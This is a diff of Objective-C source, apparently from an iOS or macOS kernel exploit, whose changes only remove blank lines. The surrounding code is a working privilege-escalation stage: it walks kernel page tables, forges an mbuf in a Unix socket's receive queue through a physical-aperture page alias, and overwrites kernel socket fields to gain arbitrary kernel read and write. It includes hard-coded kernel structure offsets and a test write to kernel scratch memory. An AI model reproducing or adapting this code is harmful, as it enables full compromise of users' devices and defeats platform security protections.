@@ -122,7 +122,6 @@ typedef struct {
     if (!self.ready || !_target.hwxCPUSubtype || !_target.socketPIDHashDescriptor || !_target.socketApertureCountPointer || !_target.socketApertureTablePointer || !_target.socketDebug) {
         return [self fail:@"socket carrier requires a verified derived layout" code:89 error:error];
     }
-
     const uint64_t pageMask = kSocketPageSize - 1;
     const uint32_t vaBits = (_target.staticKernelBase >> 40) == UINT64_C(0xffffff) ? 39 : 42;
     const uint64_t tableMask = UINT64_C(0x0000ffffffffc000);
@@ -169,7 +168,6 @@ typedef struct {
       }
       return YES;
     };
-
     @try {
         do {
             NSError* sessionError = nil;
@@ -180,7 +178,6 @@ typedef struct {
                 break;
             }
             [self emit:@"KRW inspecting socket carrier state"];
-
             if (socketpair(AF_UNIX, SOCK_STREAM, 0, fds) != 0) {
                 failure = [NSString stringWithFormat:@"Unix socket pair failed: %s", strerror(errno)];
                 break;
@@ -208,7 +205,6 @@ typedef struct {
             savedQueue[0] = (uint64_t)(uint32_t)highWater << 32;
             savedQueue[1] = (uint64_t)(uint32_t)(highWater * wasteFactor) << 32;
             savedQueue[2] = (uint64_t)(uint32_t)lowWater << 32;
-
             page = mmap(NULL, kSocketPageSize, PROT_READ | PROT_WRITE, MAP_ANON | MAP_PRIVATE, -1, 0);
             if (page == MAP_FAILED || ((uintptr_t)page & pageMask)) {
                 failure = @"socket carrier could not allocate an aligned page";
@@ -222,7 +218,6 @@ typedef struct {
             memset(page, 0, kSocketPageSize);
             uint64_t* marker = (uint64_t*)((uint8_t*)page + 0x300);
             *marker = originalMarker;
-
             // Walk the app page's three table levels and prove its alias by marker readback.
             uint64_t descriptor = 0;
             if (!readWord(_target.socketPIDHashDescriptor + self.slide, &descriptor, @"process hash descriptor")) break;
@@ -273,7 +268,6 @@ typedef struct {
             KRWPAPTRange* rangeCache = rangeStorage;
             __block BOOL rangeCountKnown = NO;
             __block unsigned rangeCount = 0;
-
             // Scan at most 64 live ranges. Accept only a complete 16 KiB page
             // inside both the physical and virtual spans.
             NSInteger (^tryRange)(unsigned, uint64_t, uint64_t*) = ^NSInteger(unsigned rangeIndex, uint64_t physical, uint64_t* alias) {
@@ -346,7 +340,6 @@ typedef struct {
               failure = @"physical page is absent from aperture ranges";
               return NO;
             };
-
             uint64_t table = rootVA, tablePhysical[3] = {rootPA, 0, 0};
             uint64_t leaf = 0;
             for (unsigned level = 0; level < 3; ++level) {
@@ -372,7 +365,6 @@ typedef struct {
                 failure = failure ?: @"shared-page alias marker did not match";
                 break;
             }
-
             uint64_t fileTable = 0, fileproc = 0, fileglob = 0;
             uint64_t slot = 0;
             if (!readPointer(selfProc + 0xf8, &fileTable, @"process file table") || __builtin_mul_overflow((uint64_t)fds[1], 8ULL, &slot) || __builtin_add_overflow(fileTable, slot, &slot) ||
@@ -381,7 +373,6 @@ typedef struct {
                 failure = failure ?: @"receive descriptor chain is invalid";
                 break;
             }
-
             // The new socket must still have an empty, compressible receive queue.
             uint64_t flagsAndIdeal = 0, socketDebug = 0;
             if (!readWord(socketAddress + 0xf0, &flagsAndIdeal, @"receive buffer flags") || !readWord(_target.socketDebug + self.slide, &socketDebug, @"socket debug setting")) break;
@@ -389,20 +380,17 @@ typedef struct {
                 failure = @"receive queue cannot use message compression";
                 break;
             }
-
             NSError* sessionEndError = nil;
             if (![self endBulkReadSessionWithError:&sessionEndError]) {
                 failure = [NSString stringWithFormat:@"socket setup read cleanup failed: %@", sessionEndError.localizedDescription ?: @"unknown"];
                 break;
             }
             setupReadSessionOpen = NO;
-
             KRWSocketMessageHeader* message = (KRWSocketMessageHeader*)((uint8_t*)page + 0x100);
             message->type = 1;   // MT_DATA: ordinary socket payload.
             message->flags = 1;  // M_EXT: data has a separate extent.
             message->extentReference = pageAlias + 0x200;
             SocketSetRange(message, socketAddress + 0x70, sizeof(savedQueue), 0);
-
             // ANE changes only the tail. The next send installs all six queue words.
             setupWrites |= 1U << 4;
             if (![self write64MaxAtAddress:socketAddress + 0x90 value:pageAlias + 0x100 error:&operationError]) {
@@ -424,7 +412,6 @@ typedef struct {
                 break;
             }
             SocketSetRange(message, pageAlias + 0x300, 8, 8);
-
             uint64_t value = 0;
             if (recv(fds[1], &value, sizeof(value), MSG_PEEK | MSG_DONTWAIT) != sizeof(value) || value != originalMarker) {
                 failure = [NSString stringWithFormat:@"socket carrier read failed errno=%d value=%@", errno, KRWHex64(value)];
@@ -441,7 +428,6 @@ typedef struct {
                 break;
             }
             SocketSetRange(message, pageAlias + 0x300, 8, 8);
-
             // Prove one reversible eight-byte kernel write inside reserved scratch.
             scratchAddress = self.reversibleScratchBase;
             if (!scratchAddress || !KRWIsCanonicalKernelAddress(scratchAddress) || (scratchAddress & 7) != 0) {
@@ -596,7 +582,6 @@ typedef struct {
     KRWSocketMessageHeader* message = (KRWSocketMessageHeader*)((uint8_t*)_socket.page + 0x100);
     SocketSetRange(message, address, (uint32_t)size, 0);
     ssize_t written = send(_socket.fds[0], input, size, MSG_DONTWAIT);
-
     // Each append raises the count; the second send restores it to eight.
     SocketSetRange(message, _socket.kernelSocket + 0x70, 8, 0);
     ssize_t normalized = send(_socket.fds[0], &_socket.savedQueue[0], 8, MSG_DONTWAIT);
@@ -638,7 +623,6 @@ typedef struct {
         }
         _socket.queueRestored = YES;
     }
-
     // Normal socket getters verify both receive limits after restoration.
     if (_socket.fds[1] >= 0) {
         int highWater = 0, lowWater = 0;
@@ -649,7 +633,6 @@ typedef struct {
             return [self fail:@"stable socket receive limits did not restore; carrier retained" code:93 error:error];
         }
     }
-
     // Keep failed releases recorded so a later deinit can retry them.
     NSMutableArray<NSString*>* releaseErrors = [NSMutableArray array];
     for (unsigned index = 0; index < 2; ++index) {
